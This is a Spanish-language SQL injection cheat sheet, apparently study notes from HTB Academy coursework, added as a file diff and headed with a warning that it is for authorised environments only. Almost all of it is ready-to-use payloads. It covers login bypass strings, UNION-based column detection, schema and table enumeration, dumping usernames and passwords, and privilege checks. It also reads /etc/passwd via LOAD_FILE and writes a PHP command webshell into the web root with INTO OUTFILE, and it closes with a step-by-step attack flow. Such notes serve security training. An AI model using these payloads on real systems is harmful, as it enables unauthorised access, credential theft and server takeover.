@@ -1,0 +1,101 @@
+================================================================================
+                      SQL INJECTION CHEAT SHEET — HTB Academy
+================================================================================
+  [!] Solo para entornos controlados y con autorización expresa.
+================================================================================
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  AUTH BYPASS
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+  admin' or '1'='1                    Auth bypass básico
+  admin')-- -                         Auth bypass con comentario (cierra paréntesis)
+  admin'-- -                          Auth bypass comentando el resto de la query
+  ' OR 1=1-- -                        Auth bypass genérico
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  UNION INJECTION
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+  ' order by 1-- -                            Detectar nº columnas con ORDER BY
+                                              (incrementar hasta error, restar 1)
+
+  cn' UNION select 1,2,3-- -                 Detectar columnas con UNION
+                                              (ajustar nº hasta que funcione)
+
+  cn' UNION select 1,@@version,3,4-- -       UNION básico — exfiltrar versión
+
+  UNION select username,2,3,4 from passwords-- -   UNION para 4 columnas
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  DB ENUMERATION
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+  SELECT @@version
+      Fingerprint MySQL (con output)
+
+  SELECT SLEEP(5)
+      Fingerprint MySQL (sin output — blind)
+
+  cn' UNION select 1,database(),2,3-- -
+      Nombre de la base de datos actual
+
+  cn' UNION select 1,schema_name,3,4 from INFORMATION_SCHEMA.SCHEMATA-- -
+      Listar todas las bases de datos
+
+  cn' UNION select 1,TABLE_NAME,TABLE_SCHEMA,4 from INFORMATION_SCHEMA.TABLES
+  where table_schema='dev'-- -
+      Listar todas las tablas de una DB específica
+
+  cn' UNION select 1,COLUMN_NAME,TABLE_NAME,TABLE_SCHEMA from
+  INFORMATION_SCHEMA.COLUMNS where table_name='credentials'-- -
+      Listar columnas de una tabla específica
+
+  cn' UNION select 1,username,password,4 from dev.credentials-- -
+      Volcar datos de tabla en otra DB
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  PRIVILEGES
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+  cn' UNION SELECT 1,user(),3,4-- -
+      Usuario actual de la DB
+
+  cn' UNION SELECT 1,super_priv,3,4 FROM mysql.user WHERE user="root"-- -
+      Comprobar si el usuario tiene privilegios de admin
+
+  cn' UNION SELECT 1,grantee,privilege_type,is_grantable FROM
+  information_schema.user_privileges WHERE grantee="'root'@'localhost'"-- -
+      Listar todos los privilegios del usuario
+
+  cn' UNION SELECT 1,variable_name,variable_value,4 FROM
+  information_schema.global_variables where variable_name="secure_file_priv"-- -
+      Ver directorios accesibles desde MySQL (FILE privilege)
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  FILE INJECTION
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+  cn' UNION SELECT 1,LOAD_FILE("/etc/passwd"),3,4-- -
+      Leer archivo local del servidor
+
+  select 'pwned!' into outfile '/var/www/html/proof.txt'
+      Escribir string a archivo local
+
+  cn' union select "","<?php system($_REQUEST[0]); ?>","","" into outfile
+  '/var/www/html/shell.php'-- -
+      Escribir webshell en el directorio web
+
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+  FLUJO DE ATAQUE — REFERENCIA RÁPIDA
+━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━━
+
+  1. Detectar inyección    Probar con ' y ver si hay error SQL
+  2. Nº de columnas        ORDER BY N-- -  (incrementar hasta error, restar 1)
+  3. Columnas visibles     UNION SELECT 1,2,3,N-- -  (ver qué números aparecen)
+  4. Fingerprint DB        @@version  /  database()  /  user()
+  5. Enumerar              INFORMATION_SCHEMA → SCHEMATA → TABLES → COLUMNS
+  6. Exfiltrar datos       UNION SELECT col1,col2 from db.table-- -
+  7. Escalar (FILE priv)   LOAD_FILE() para leer / INTO OUTFILE para webshell
+
+================================================================================
